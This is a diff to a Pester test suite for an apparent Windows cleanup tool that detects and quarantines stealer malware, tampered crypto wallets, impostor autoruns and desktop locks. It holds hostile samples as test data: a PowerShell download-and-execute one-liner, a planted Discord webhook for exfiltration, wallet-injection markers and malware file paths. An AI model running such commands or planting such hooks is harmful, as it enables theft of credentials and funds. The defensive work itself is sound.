@@ -587,6 +587,29 @@ Describe 'Stolen data and stealer restarts' {
         @($script:Findings | Where-Object { $_.Rule -eq 'STEALER-LEFTOVER' -and $_.Tier -eq 'Fix' }).Count | Should -Be 2
     }
 
+    It 'finds the files AmcaStealer, Skuld and Powercat leave behind' {
+        $places = $script:Places
+        New-Item -ItemType Directory -Path (Join-Path $places.Temp 'WinSysSvc\resources\pypython'), (Join-Path $places.LocalAppData 'ServiceHelper'),
+            (Join-Path $places.AppData 'Microsoft\Protect') -Force | Out-Null
+        foreach ($file in @((Join-Path $places.Temp 'abe_worker_4312.py'), (Join-Path $places.LocalAppData 'ServiceHelper\runsys.vbs'),
+                (Join-Path $places.AppData 'Microsoft\Protect\SecurityHealthSystray.exe'), (Join-Path $places.UserProfile 'SquirrelInteractive.bin'))) { Set-Content -LiteralPath $file -Value 'x' }
+        Test-StolenData @places
+        $hits = @($script:Findings | Where-Object { $_.Rule -eq 'STEALER-LEFTOVER' })
+        $hits.Count | Should -Be 5
+        @($hits | Where-Object { $_.Tier -ne 'Fix' }).Count | Should -Be 0
+    }
+
+    It 'does not judge a folder by its name alone' {
+        $places = $script:Places
+        foreach ($name in @('ServiceHelper', 'HostService')) {
+            New-Item -ItemType Directory -Path (Join-Path $places.LocalAppData $name) | Out-Null
+            Set-Content -LiteralPath (Join-Path $places.LocalAppData ($name + '\settings.json')) -Value '{}'
+        }
+        New-Item -ItemType Directory -Path (Join-Path $places.Temp 'WinSysSvc') | Out-Null
+        Test-StolenData @places
+        $script:Findings.Count | Should -Be 0
+    }
+
     It 'asks about a packed Python program at startup, and is sure once Discord is injected' {
         $startup = Join-Path $script:Case 'startup'
         New-Item -ItemType Directory -Path $startup | Out-Null
@@ -635,6 +658,414 @@ Describe 'Stolen data and stealer restarts' {
         $verdict = Get-ClickFixVerdict -Text 'powershell -w h -ep bypass -c "Start-BitsTransfer -Source https://shop.example/vendor/jquery/img.png -Destination $env:USERPROFILE\Pictures\a.exe; Start-Process $env:USERPROFILE\Pictures\a.exe"'
         $verdict.Match | Should -BeTrue
         (Get-ClickFixVerdict -Text 'Start-BitsTransfer -Source https://download.example/file.iso -Destination D:\file.iso').Match | Should -BeFalse
+    }
+}
+
+Describe 'Crypto wallet programs' {
+
+    BeforeAll {
+        $script:StockLicence = "Copyright (c) Electron contributors`nPermission is hereby granted, free of charge, to any person obtaining a copy`nhttps://example.org/licence"
+
+        function New-WalletArchive {
+            param([string]$Path, [string]$Code)
+            $latin = [Text.Encoding]::GetEncoding(28591)
+            $json = $latin.GetBytes('{"files":{"main.js":{"size":' + $Code.Length + ',"offset":"0"}}}')
+            $all = New-Object System.Collections.Generic.List[byte]
+            foreach ($number in @(4, ($json.Length + 8), ($json.Length + 4), $json.Length)) { $all.AddRange([BitConverter]::GetBytes([uint32]$number)) }
+            $all.AddRange([byte[]]$json)
+            $all.AddRange([byte[]]$latin.GetBytes($Code))
+            [IO.File]::WriteAllBytes($Path, $all.ToArray())
+        }
+
+        # The smallest file with a resource section, which is all that is read.
+        function New-WalletProgram {
+            param([string]$Path, [string]$Hash = '')
+            $bytes = New-Object byte[] 8192
+            $put = { param($at, $data) [Array]::Copy([byte[]]$data, 0, $bytes, $at, $data.Length) }
+            & $put 0 ([byte[]](0x4D, 0x5A))
+            & $put 0x3C ([BitConverter]::GetBytes([int]0x80))
+            & $put 0x86 ([BitConverter]::GetBytes([uint16]2))
+            & $put 0x94 ([BitConverter]::GetBytes([uint16]0xF0))
+            $table = 0x80 + 24 + 0xF0
+            & $put $table ([Text.Encoding]::ASCII.GetBytes('.text'))
+            & $put ($table + 40) ([Text.Encoding]::ASCII.GetBytes('.rsrc'))
+            & $put ($table + 56) ([BitConverter]::GetBytes([uint32]4096))
+            & $put ($table + 60) ([BitConverter]::GetBytes([uint32]4096))
+            if ($Hash) { & $put 4200 ([Text.Encoding]::ASCII.GetBytes('[{"file":"resources\\app.asar","alg":"SHA256","value":"' + $Hash.ToLowerInvariant() + '"}]')) }
+            [IO.File]::WriteAllBytes($Path, $bytes)
+        }
+
+        function New-Wallet {
+            param([string]$Code = 'unlock(){ return seed }', [string]$Licence = $script:StockLicence, [string]$Kind = 'exodus')
+            $local = Join-Path $TestDrive ('wallet-' + [guid]::NewGuid().ToString('N'))
+            $folder = Join-Path $local 'exodus\app-26.1.5'
+            $licenceName = 'LICENSE'
+            if ($Kind -eq 'atomic') { $folder = Join-Path $local 'Programs\atomic'; $licenceName = 'LICENSE.electron.txt' }
+            New-Item -ItemType Directory -Path (Join-Path $folder 'resources') -Force | Out-Null
+            Set-Content -LiteralPath (Join-Path $folder $licenceName) -Value $Licence
+            New-WalletArchive -Path (Join-Path $folder 'resources\app.asar') -Code $Code
+            return [pscustomobject]@{ Local = $local; Folder = $folder; Archive = (Join-Path $folder 'resources\app.asar'); Licence = (Join-Path $folder $licenceName) }
+        }
+    }
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Actions     = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:SilentScan  = $true
+        $script:QuarantineRoot = Join-Path $TestDrive ('q-' + [guid]::NewGuid().ToString('N'))
+        $script:QuarantineDir  = Join-Path $script:QuarantineRoot 'run'
+    }
+
+    It 'leaves an unchanged wallet alone' {
+        foreach ($kind in @('exodus', 'atomic')) { Test-WalletApps -LocalAppData (New-Wallet -Kind $kind).Local }
+        Test-WalletApps -LocalAppData (Join-Path $TestDrive 'none')
+        $script:Findings.Count | Should -Be 0
+        Test-WalletChanged | Should -BeFalse
+    }
+
+    It 'finds the webhook a changed wallet reads from its licence file, removes both files and restores them' {
+        $wallet = New-Wallet -Licence ($script:StockLicence + "`nhttps://discord.com/api/webhooks/1360401843963826236/SECRETKEY")
+        $before = Get-FileSha256 $wallet.Archive
+        Test-WalletApps -LocalAppData $wallet.Local
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'WALLET-ORDERS'
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        ($script:Findings[0] | ConvertTo-Json -Depth 4) | Should -Not -Match 'SECRETKEY|1360401843963826236'
+
+        (Invoke-Finding $script:Findings[0]).Result | Should -Be 'quarantined'
+        Test-Path -LiteralPath $wallet.Archive | Should -BeFalse
+        Test-Path -LiteralPath $wallet.Licence | Should -BeFalse
+        $script:Findings.Clear(); $script:Targets = @{}
+        Test-WalletApps -LocalAppData $wallet.Local
+        $script:Findings.Count | Should -Be 0
+
+        Write-Manifest
+        Invoke-Restore -ManifestPath (Join-Path $script:QuarantineDir 'manifest.csv')
+        Get-FileSha256 $wallet.Archive | Should -Be $before
+        Test-Path -LiteralPath $wallet.Licence | Should -BeTrue
+    }
+
+    It 'finds a licence file that was replaced by a tracking number' {
+        Test-WalletApps -LocalAppData (New-Wallet -Kind 'atomic' -Licence '5f0c7a5e-0b52-4c0e-9f0e-1d2a3b4c5d6e').Local
+        $script:Findings[0].Rule | Should -Be 'WALLET-ORDERS'
+        $script:Findings[0].Detail | Should -Match 'tracking number'
+        Get-WalletLicenceVerdict -Text $script:StockLicence | Should -Be ''
+        Get-WalletLicenceVerdict -Text '' | Should -Be ''
+    }
+
+    It 'finds injected code in the archive' {
+        Test-WalletApps -LocalAppData (New-Wallet -Code 'embeds:[{title:"Exodus Injection",footer:"made by hackirby"}]').Local
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'WALLET-ARCHIVE'
+        $script:Findings[0].Tier | Should -Be 'Fix'
+        Test-WalletChanged | Should -BeTrue
+    }
+
+    It 'finds text that lies across two pieces of a large file' {
+        $path = Join-Path $TestDrive 'large.bin'
+        $bytes = New-Object byte[] (8MB + 4096)
+        $word = [Text.Encoding]::ASCII.GetBytes('SquirrelInteractive.bin')
+        [Array]::Copy($word, 0, $bytes, 8MB - 10, $word.Length)
+        [IO.File]::WriteAllBytes($path, $bytes)
+        Find-FileText -Path $path -Needles @('SquirrelInteractive.bin', 'hackirby') | Should -Be 'SquirrelInteractive.bin'
+        @(Find-FileText -Path (Join-Path $TestDrive 'missing.bin') -Needles @('x')).Count | Should -Be 0
+    }
+
+    It 'compares the archive with the checksum inside the program' {
+        $wallet = New-Wallet
+        $real = Get-AsarHeaderHash $wallet.Archive
+        $real | Should -Match '^[0-9A-F]{64}$'
+        $program = Join-Path $wallet.Folder 'Exodus.exe'
+
+        New-WalletProgram -Path $program
+        Get-BuiltInAsarHash $program | Should -Be ''
+        Test-WalletApps -LocalAppData $wallet.Local
+        New-WalletProgram -Path $program -Hash $real
+        Get-BuiltInAsarHash $program | Should -Be $real
+        Test-WalletApps -LocalAppData $wallet.Local
+        $script:Findings.Count | Should -Be 0
+
+        New-WalletArchive -Path $wallet.Archive -Code 'unlock(){ return seed } /* repacked */'
+        Test-WalletApps -LocalAppData $wallet.Local
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Tier | Should -Be 'Review'
+    }
+
+    It 'finds an extra start folder and a DLL with a system name' {
+        $wallet = New-Wallet
+        $start = Join-Path $wallet.Folder 'resources\app'
+        New-Item -ItemType Directory -Path $start | Out-Null
+        Set-Content -LiteralPath (Join-Path $start 'index.js') -Value 'require("../app.asar")'
+        Set-Content -LiteralPath (Join-Path $wallet.Folder 'version.dll') -Value 'MZ'
+        Set-Content -LiteralPath (Join-Path $wallet.Folder 'ffmpeg.dll') -Value 'MZ'
+        Test-WalletApps -LocalAppData $wallet.Local
+        @($script:Findings | ForEach-Object { $_.Rule }) | Should -Be @('WALLET-START', 'WALLET-DLL')
+        @($script:Findings | ForEach-Object { $_.Tier }) | Should -Be @('Review', 'Fix')
+    }
+
+    It 'closes the wallet before its files are moved' {
+        $targets = @([pscustomobject]@{ Action = 'Quarantine'; Target = 'C:\Users\a\AppData\Local\exodus\app-26.1.5\LICENSE' })
+        Mock Get-Process { [pscustomobject]@{ Name = $Name } }
+        Get-AffectedApps -Targets $targets | Should -Be 'Exodus'
+    }
+
+    It 'puts the wallet first in the recovery steps' {
+        $titles = @(Get-RecoverySteps -Infected -WalletChanged | ForEach-Object { $_.Title })
+        $titles[1] | Should -Match 'crypto wallet'
+        @(Get-RecoverySteps -Infected | ForEach-Object { $_.Title }) -join '|' | Should -Not -Match 'right now'
+        New-RecoveryHtml -Infected -WalletChanged | Should -Match 'official site'
+    }
+}
+
+Describe 'Programs behind a trusted name' {
+
+    BeforeAll {
+        $script:TrustKey = 'HKCU:\Software\MBSR-Run-' + [guid]::NewGuid().ToString('N')
+        # A Windows program with a few bytes added: it still says Microsoft,
+        # but the signature no longer covers it.
+        function New-UnsignedProgram {
+            param([string]$Name)
+            $folder = Join-Path $TestDrive ('AppData\Local\' + [guid]::NewGuid().ToString('N'))
+            New-Item -ItemType Directory -Path $folder -Force | Out-Null
+            $path = Join-Path $folder $Name
+            [IO.File]::WriteAllBytes($path, ([IO.File]::ReadAllBytes((Join-Path $env:SystemRoot 'System32\where.exe')) + [byte[]](1, 2, 3)))
+            return $path
+        }
+        function Set-RunValue {
+            param([string]$Name, [string]$Value)
+            if (-not (Test-Path -LiteralPath $script:TrustKey)) { New-Item -Path $script:TrustKey -Force | Out-Null }
+            New-ItemProperty -LiteralPath $script:TrustKey -Name $Name -Value $Value -Force | Out-Null
+        }
+    }
+
+    AfterAll { if (Test-Path -LiteralPath $script:TrustKey) { Remove-Item -LiteralPath $script:TrustKey -Recurse -Force } }
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Actions     = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:SilentScan  = $true
+        $script:QuarantineRoot = Join-Path $TestDrive ('q-' + [guid]::NewGuid().ToString('N'))
+        $script:QuarantineDir  = Join-Path $script:QuarantineRoot 'run'
+        if (Test-Path -LiteralPath $script:TrustKey) { Remove-Item -LiteralPath $script:TrustKey -Recurse -Force }
+    }
+
+    It 'removes the AmcaStealer autorun and its program, and can put them back' {
+        $program = New-UnsignedProgram 'WindowsSystemService.exe'
+        Set-RunValue 'WindowsSystemService' ('"' + $program + '" --silent')
+        Test-RunKeys -Keys @($script:TrustKey)
+        @($script:Findings | ForEach-Object { $_.Rule }) | Should -Be @('RUN-IMPOSTOR', 'IMPOSTOR-PROGRAM')
+        @($script:Findings | ForEach-Object { $_.Tier }) | Should -Be @('Fix', 'Fix')
+        foreach ($finding in $script:Findings.ToArray()) { @('removed', 'quarantined') | Should -Contain (Invoke-Finding $finding).Result }
+        Test-Path -LiteralPath $program | Should -BeFalse
+        (Get-Item -LiteralPath $script:TrustKey).GetValueNames() | Should -Not -Contain 'WindowsSystemService'
+        Write-Manifest
+        Invoke-Restore -ManifestPath (Join-Path $script:QuarantineDir 'manifest.csv')
+        Test-Path -LiteralPath $program | Should -BeTrue
+        (Get-Item -LiteralPath $script:TrustKey).GetValue('WindowsSystemService') | Should -Match '--silent'
+    }
+
+    It 'knows the autorun entries of Skuld and Powercat' {
+        (Get-ImpostorVerdict -Name 'Realtek HD Audio Universal Service' -Command 'C:\Users\a\AppData\Roaming\Microsoft\Protect\SecurityHealthSystray.exe').High | Should -BeTrue
+        (Get-ImpostorVerdict -Name 'Display Calibration' -Command '"C:\Users\a\AppData\Local\Java\jre\bin\javaw.exe" -jar "C:\Users\a\AppData\Local\Microsoft\GameDVR\mscorlib.dll"').High | Should -BeTrue
+        (Get-ImpostorVerdict -Name 'Realtek HD Audio Universal Service' -Command '"C:\Program Files\Realtek\Audio\HDA\RtkAudUService64.exe" -background').High | Should -BeFalse
+        (Get-ImpostorVerdict -Name 'SecurityHealth' -Command '%windir%\system32\SecurityHealthSystray.exe').High | Should -BeFalse
+        (Get-ImpostorVerdict -Name 'Display Calibration' -Command 'C:\Windows\System32\dccw.exe').High | Should -BeFalse
+    }
+
+    It 'checks who signed a program that uses the name of a vendor' {
+        $program = New-UnsignedProgram 'updater.exe'
+        (Get-ImpostorVerdict -Name 'GoogleUpdateTaskMachineCore' -Command $program).High | Should -BeTrue
+        (Get-ImpostorVerdict -Name 'Adobe Acrobat Update' -Command $program).Reason | Should -Match 'Adobe did not sign'
+        Mock Get-SignerClaim { [pscustomobject]@{ Subject = 'CN=Google LLC, O=Google LLC, C=US'; SelfSigned = $false; Famous = 'Google LLC' } }
+        Mock Test-IsSigned { $true }
+        (Get-ImpostorVerdict -Name 'GoogleUpdateTaskMachineCore' -Command $program).Reason | Should -Be ''
+    }
+
+    It 'asks about an unsigned program that says it is from Microsoft' {
+        Set-RunValue 'Helper' (New-UnsignedProgram 'helper.exe')
+        Test-RunKeys -Keys @($script:TrustKey)
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Severity | Should -Be 'Medium'
+        $script:Findings[0].Tier | Should -Be 'Review'
+    }
+
+    It 'ignores normal entries' {
+        Set-RunValue 'OneDrive' '"C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background'
+        Set-RunValue 'Tool' '"C:\Program Files\Vendor\tool.exe"'
+        Test-RunKeys -Keys @($script:TrustKey)
+        $script:Findings.Count | Should -Be 0
+    }
+
+    It 'reads who a program says it is from' {
+        $claim = Get-SignerClaim (Join-Path $env:SystemRoot 'explorer.exe')
+        $claim.Famous | Should -Match '^Microsoft'
+        $claim.SelfSigned | Should -BeFalse
+        (Get-SignerClaim (New-UnsignedProgram 'plain.exe')).Subject | Should -Be ''
+    }
+
+    It 'stops a program with a forged Microsoft certificate' {
+        Mock Get-SignerClaim { [pscustomobject]@{ Subject = 'CN=Microsoft Corporation, OU=Windows System Service'; SelfSigned = $true; Famous = 'Microsoft Corporation' } }
+        $process = [pscustomobject]@{ ProcessName = 'WindowsSystemService'; Id = 999999; Path = 'C:\Users\a\AppData\Local\Temp\WinSysSvc\WindowsSystemService.exe' }
+        $system = [pscustomobject]@{ ProcessName = 'tool'; Id = 999998; Path = 'C:\Program Files\Tool\tool.exe' }
+        Test-MaliciousProcesses -Processes @($process, $system)
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'IMPOSTOR-PROCESS'
+        $script:Findings[0].Action | Should -Be 'StopProcess'
+    }
+
+    It 'removes a scheduled task that only borrows the name of a vendor' {
+        $program = New-UnsignedProgram 'svc.exe'
+        $task = [pscustomobject]@{ TaskName = 'GoogleUpdateTaskMachineCore'; TaskPath = '\'; Actions = @([pscustomobject]@{ Execute = $program; Arguments = '' }) }
+        Test-ScheduledTasks -Tasks @($task)
+        @($script:Findings | ForEach-Object { $_.Rule }) | Should -Be @('TASK-IMPOSTOR', 'IMPOSTOR-PROGRAM')
+        $script:Findings[0].Action | Should -Be 'UnregisterTask'
+    }
+
+    It 'finds a WMI consumer that starts an unsigned program from the profile' {
+        $bad = [pscustomobject]@{ Name = 'WinUpdateS-1-5'; CommandLineTemplate = (New-UnsignedProgram 'w.exe'); ExecutablePath = '' }
+        $good = [pscustomobject]@{ Name = 'BVTConsumer'; CommandLineTemplate = 'C:\Program Files\Vendor\w.exe'; ExecutablePath = '' }
+        Test-WmiPersistence -Consumers @($bad, $good)
+        $mine = @($script:Findings | Where-Object { $_.Rule -eq 'WMI-CONSUMER' })
+        $mine.Count | Should -Be 1
+        $mine[0].Detail | Should -Match 'unsigned program'
+    }
+}
+
+Describe 'Disguised Java programs' {
+
+    BeforeAll {
+        Add-Type -AssemblyName System.IO.Compression
+        function New-JavaFile {
+            param([string]$Path, [string[]]$Names = @('META-INF/MANIFEST.MF', 'a/b.class'))
+            New-Item -ItemType Directory -Path (Split-Path -Parent $Path) -Force | Out-Null
+            $stream = [IO.File]::Create($Path)
+            $zip = New-Object IO.Compression.ZipArchive($stream, [IO.Compression.ZipArchiveMode]::Create)
+            foreach ($name in $Names) { [void]$zip.CreateEntry($name) }
+            $zip.Dispose(); $stream.Dispose()
+        }
+    }
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:SilentScan  = $true
+    }
+
+    It 'finds a Java program with the name of a system DLL' {
+        $folder = Join-Path $TestDrive ('dvr-' + [guid]::NewGuid().ToString('N'))
+        New-JavaFile -Path (Join-Path $folder 'mscorlib.dll')
+        New-JavaFile -Path (Join-Path $folder 'game.jar')
+        New-JavaFile -Path (Join-Path $folder 'theme.dll') -Names @('readme.txt')
+        Set-Content -LiteralPath (Join-Path $folder 'real.dll') -Value ('MZ' + ('a' * 300))
+        Test-DisguisedJava -Folders @(@{ Path = $folder; Depth = 1 })
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Target | Should -Match 'mscorlib\.dll$'
+        $script:Findings[0].Tier | Should -Be 'Fix'
+    }
+
+    It 'reads which file a java command starts' {
+        Get-JavaProgramPath '"C:\j\javaw.exe" -Xmx1G -jar "C:\Users\a b\x.dll" run' | Should -Be 'C:\Users\a b\x.dll'
+        Get-JavaProgramPath 'java -cp jd-gui.jar IllllIIllll' | Should -Be 'jd-gui.jar'
+        Get-JavaProgramPath 'javaw.exe -cp C:\g\a.jar;C:\g\b.jar net.minecraft.Main' | Should -Be ''
+        Get-JavaProgramPath 'C:\tools\myjava.exe -jar x.dll' | Should -Be ''
+        Get-JavaProgramPath '' | Should -Be ''
+    }
+
+    It 'rates a disguised Java autorun as an infection and a normal one as a question' {
+        (Get-CommandRisk 'javaw.exe -jar C:\Tools\System.Net.Http.dll').Score | Should -BeGreaterOrEqual 5
+        $user = Get-CommandRisk '"C:\Program Files\Java\bin\javaw.exe" -jar C:\Users\a\AppData\Roaming\app\app.jar'
+        $user.Score | Should -BeGreaterOrEqual 3
+        $user.Score | Should -BeLessThan 5
+        (Get-CommandRisk '"C:\Program Files\Java\bin\javaw.exe" -jar "C:\Program Files\App\app.jar"').Score | Should -Be 0
+    }
+
+    It 'stops Java while it runs a disguised program' {
+        $bad = [pscustomobject]@{ ProcessName = 'javaw'; Id = 999997; Path = 'C:\Users\a\AppData\Local\Java\jre\bin\javaw.exe'; CommandLine = 'javaw.exe -jar C:\Users\a\AppData\Local\Microsoft\GameDVR\libcef.dll' }
+        $game = [pscustomobject]@{ ProcessName = 'javaw'; Id = 999996; Path = 'C:\Program Files\Java\bin\javaw.exe'; CommandLine = 'javaw.exe -jar C:\Games\launcher.jar' }
+        Test-MaliciousProcesses -Processes @($bad, $game)
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Rule | Should -Be 'JAVA-PROCESS'
+        $script:Findings[0].Tier | Should -Be 'Fix'
+    }
+}
+
+Describe 'Blocked browsers and a locked desktop' {
+
+    BeforeAll {
+        $script:LockKey = 'HKCU:\Software\MBSR-Lock-' + [guid]::NewGuid().ToString('N')
+        function Set-LockValue {
+            param([string]$Key, [string]$Name, $Value, [string]$Type = 'DWord')
+            $path = $script:LockKey + '\' + $Key
+            if (-not (Test-Path -LiteralPath $path)) { New-Item -Path $path -Force | Out-Null }
+            New-ItemProperty -LiteralPath $path -Name $Name -Value $Value -PropertyType $Type -Force | Out-Null
+        }
+        function Invoke-LockCheck {
+            Test-LockedDesktop -PolicyKeys @("$($script:LockKey)\Policy") -AdvancedKey "$($script:LockKey)\Advanced" -KeyboardKey "$($script:LockKey)\Keyboard"
+        }
+    }
+
+    AfterAll { if (Test-Path -LiteralPath $script:LockKey) { Remove-Item -LiteralPath $script:LockKey -Recurse -Force } }
+
+    BeforeEach {
+        $script:Findings    = New-Object System.Collections.Generic.List[object]
+        $script:Actions     = New-Object System.Collections.Generic.List[object]
+        $script:Targets     = @{}
+        $script:CheckBuffer = New-Object System.Collections.Generic.List[object]
+        $script:CheckOpen   = $false
+        $script:SilentScan  = $true
+        $script:QuarantineRoot = Join-Path $TestDrive ('q-' + [guid]::NewGuid().ToString('N'))
+        $script:QuarantineDir  = Join-Path $script:QuarantineRoot 'run'
+        if (Test-Path -LiteralPath $script:LockKey) { Remove-Item -LiteralPath $script:LockKey -Recurse -Force }
+    }
+
+    It 'unblocks the browsers and the desktop HADES locks, and can restore the values' {
+        $map = [Convert]::FromBase64String('AAAAAAAAAAADAAAAAABb4AAAXOAAAAAA')
+        Set-LockValue 'Policy' 'DisallowRun' 1
+        $number = 0
+        foreach ($name in @('chrome.exe', 'msedge.exe', 'firefox.exe', 'opera.exe', 'brave.exe', 'game.exe')) { $number++; Set-LockValue 'Policy\DisallowRun' ([string]$number) $name 'String' }
+        foreach ($name in @('NoWinKeys', 'NoViewContextMenu')) { Set-LockValue 'Policy' $name 1 }
+        Set-LockValue 'Advanced' 'HideIcons' 1
+        Set-LockValue 'Keyboard' 'Scancode Map' $map 'Binary'
+
+        Invoke-LockCheck
+        @($script:Findings | Where-Object { $_.Rule -eq 'PROGRAM-BLOCKED' }).Count | Should -Be 5
+        @($script:Findings | Where-Object { $_.Rule -eq 'DESKTOP-LOCKED' }).Count | Should -Be 4
+        @($script:Findings | Where-Object { $_.Tier -ne 'Fix' }).Count | Should -Be 0
+        foreach ($finding in $script:Findings.ToArray()) { (Invoke-Finding $finding).Result | Should -Be 'removed' }
+
+        (Get-Item -LiteralPath "$($script:LockKey)\Policy\DisallowRun").GetValueNames() | Should -Be @('6')
+        (Get-Item -LiteralPath "$($script:LockKey)\Keyboard").GetValueNames().Count | Should -Be 0
+        Write-Manifest
+        Invoke-Restore -ManifestPath (Join-Path $script:QuarantineDir 'manifest.csv')
+        [Convert]::ToBase64String((Get-Item -LiteralPath "$($script:LockKey)\Keyboard").GetValue('Scancode Map')) | Should -Be ([Convert]::ToBase64String($map))
+        (Get-Item -LiteralPath "$($script:LockKey)\Policy\DisallowRun").GetValue('1') | Should -Be 'chrome.exe'
+    }
+
+    It 'asks when a single browser is blocked' {
+        Set-LockValue 'Policy' 'DisallowRun' 1
+        Set-LockValue 'Policy\DisallowRun' '1' 'chrome.exe' 'String'
+        Invoke-LockCheck
+        $script:Findings.Count | Should -Be 1
+        $script:Findings[0].Tier | Should -Be 'Review'
+    }
+
+    It 'ignores personal choices and a list that is switched off' {
+        Set-LockValue 'Policy' 'NoWinKeys' 1
+        Set-LockValue 'Policy' 'DisallowRun' 0
+        Set-LockValue 'Policy\DisallowRun' '1' 'chrome.exe' 'String'
+        Set-LockValue 'Advanced' 'HideIcons' 1
+        Set-LockValue 'Keyboard' 'Scancode Map' ([byte[]](0, 0, 0, 0, 0, 0, 0, 0, 3, 0, 0, 0, 0, 0, 0x5B, 0xE0, 0, 0, 0x5C, 0xE0, 0, 0, 0, 0)) 'Binary'
+        Invoke-LockCheck
+        $script:Findings.Count | Should -Be 0
     }
 }
 
@@ -1094,7 +1525,8 @@ Describe 'Weakened security settings' {
         function Invoke-SettingsCheck {
             param($Preference = (New-Preference))
             Test-SecuritySettings -Preference $Preference -ExplorerKey "$($script:SafeKey)\Explorer" `
-                -SystemPolicyKey "$($script:SafeKey)\Policy" -ToolPolicyKeys @("$($script:SafeKey)\Tools")
+                -SystemPolicyKey "$($script:SafeKey)\Policy" -ToolPolicyKeys @("$($script:SafeKey)\Tools") `
+                -DesktopKeys @{ PolicyKeys = @("$($script:SafeKey)\Desktop"); AdvancedKey = "$($script:SafeKey)\Advanced"; KeyboardKey = "$($script:SafeKey)\Keyboard" }
         }
     }
 
@@ -1119,6 +1551,9 @@ Describe 'Weakened security settings' {
         (Get-ExclusionVerdict -Kind Path -Value 'C:\Users\a\AppData\Roaming\Adobe\ARM\AdobeARM.exe').Level | Should -Be 'High'
         (Get-ExclusionVerdict -Kind Path -Value 'C:\Users\a\AppData\Local\Temp\wuauclt-b38806a7').Level | Should -Be 'High'
         (Get-ExclusionVerdict -Kind Process -Value 'Berok.exe').Level | Should -Be 'High'
+        (Get-ExclusionVerdict -Kind Path -Value 'C:\Users\a\AppData\Local\Temp\WinSysSvc').Level | Should -Be 'High'
+        (Get-ExclusionVerdict -Kind Path -Value 'C:\Users\a\AppData\Local\ServiceHelper').Level | Should -Be 'High'
+        (Get-ExclusionVerdict -Kind Path -Value 'D:\Work\ServiceHelper').Level | Should -Be ''
         (Get-ExclusionVerdict -Kind Path -Value 'C:\Program Files (x86)\Common Files\Adobe\ARM\1.0').Level | Should -Be ''
         (Get-ExclusionVerdict -Kind Path -Value 'C:\Dev\setup-abcdef12').Level | Should -Be ''
     }
@@ -3064,9 +3499,10 @@ Describe 'Cleanup verification' {
     }
 
     It 'includes the new removal checks in the verification pass' {
-        $script:VerificationChecks.Count | Should -Be 25
+        $script:VerificationChecks.Count | Should -Be 26
         $script:VerificationChecks | Should -Contain 'Test-SecuritySettings'
         $script:VerificationChecks | Should -Contain 'Test-RunMru'
+        $script:VerificationChecks | Should -Contain 'Test-WalletApps'
         $script:VerificationChecks | Should -Contain 'Test-EditorExtensions'
         $script:VerificationChecks | Should -Contain 'Test-JavaSideload'
         $script:VerificationChecks | Should -Contain 'Test-ClipboardLure'
@@ -3205,7 +3641,7 @@ Describe 'Repository files' {
         # Campaigns with no known link to the scam were removed in 3.2.0.
         $foreign = '(?i)kongtuke|suomirat|crashfix|terminalfix|mops stealer|revstealer|gta ?6|wln\.ink|pdfviewer|dutekbot|certenrollctrl'
         $files = @(Join-Path $root 'src\MrBeast-Discord-Scam-Remover.ps1'; $readme; Join-Path $root 'iocs\mrbeast-discord-scam-iocs.json')
-        $files += @(Get-ChildItem -LiteralPath $docs -File -Recurse | Where-Object { $_.Extension -in '.html', '.md', '.txt', '.xml' } | ForEach-Object { $_.FullName })
+        $files += @(Get-ChildItem -LiteralPath $docs, (Join-Path $root 'guides') -File -Recurse | Where-Object { $_.Extension -in '.html', '.md', '.txt', '.xml' } | ForEach-Object { $_.FullName })
         foreach ($file in $files) {
             [regex]::Match((Get-Content -LiteralPath $file -Raw), $foreign).Value | Should -Be '' -Because "$file is about the MrBeast scam"
         }
@@ -3273,6 +3709,31 @@ Describe 'Website' {
                 $href = $match.Groups[1].Value
                 if ($href -match '^(https?:|mailto:)') { continue }
                 Test-Path -LiteralPath (Join-Path $docs $href) | Should -BeTrue -Because "$($page.Name) links to $href"
+            }
+        }
+    }
+
+    It 'tells every story on one page only' {
+        # Google crawled the site in December 2026 and left it out of the index.
+        # Half of the text was on two or three pages at once.
+        Get-ChildItem -LiteralPath $docs -Filter *.md | Should -BeNullOrEmpty -Because 'the site has one version of each page'
+
+        $pages = [ordered]@{}
+        foreach ($page in Get-ChildItem -LiteralPath $docs -Filter *.html) {
+            $text = Get-Content -LiteralPath $page.FullName -Raw -Encoding UTF8
+            $text = $text -replace '(?s)<(script|head|header|footer)\b.*?</\1>', ' ' -replace '<[^>]+>', ' '
+            $words = @([regex]::Matches($text.ToLowerInvariant(), '[a-z0-9]+') | ForEach-Object { $_.Value })
+            $set = New-Object 'System.Collections.Generic.HashSet[string]'
+            for ($i = 0; $i -le $words.Count - 7; $i++) { [void]$set.Add($words[$i..($i + 6)] -join ' ') }
+            $pages[$page.Name] = $set
+        }
+        $names = @($pages.Keys)
+        for ($a = 0; $a -lt $names.Count; $a++) {
+            for ($b = $a + 1; $b -lt $names.Count; $b++) {
+                $shared = New-Object 'System.Collections.Generic.HashSet[string]' (, [string[]]@($pages[$names[$a]]))
+                $shared.IntersectWith($pages[$names[$b]])
+                $share = $shared.Count / [Math]::Max(1, [Math]::Min($pages[$names[$a]].Count, $pages[$names[$b]].Count))
+                $share | Should -BeLessThan 0.12 -Because "$($names[$a]) and $($names[$b]) must not repeat each other"
             }
         }
     }
